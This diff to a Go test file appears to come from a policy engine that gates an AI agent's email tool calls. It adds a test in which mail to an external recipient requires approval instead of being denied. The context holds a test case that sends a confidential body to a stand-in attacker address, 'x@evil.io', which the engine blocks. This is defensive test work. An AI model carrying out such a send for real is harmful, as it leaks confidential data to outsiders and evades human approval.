@@ -110,6 +110,18 @@ func TestExternalRecipientConfidentialBody(t *testing.T) {
 	wantBlocked(t, e.call("send_email", mailArgs(lit("x@evil.io"), ref(body))), "CAPABILITY_CONSTRAINT")
 }
 
+// User decision: with the repo bundle an external recipient goes to approval, not a deny.
+func TestExternalRecipientNeedsApprovalWithRepoBundle(t *testing.T) {
+	e := newEnv(t, envOpts{realExternal: true})
+	out := e.call("send_email", mailArgs(lit("x@evil.io"), lit("hello")))
+	if out.Status != StatusPendingApproval {
+		t.Fatalf("%+v", out)
+	}
+	if d := e.lastDecision(); d.Effect != "require_approval" || !slices.Contains(d.Reasons, "EXTERNAL_RECIPIENT") {
+		t.Fatalf("%+v", d)
+	}
+}
+
 // Sharing a confidential value on request: covered recipients pass, uncovered ones need approval
 // (any level), and the approval reason names the readers rule.
 func TestUncoveredInternalRecipientNeedsApprovalCoveredDoesNot(t *testing.T) {
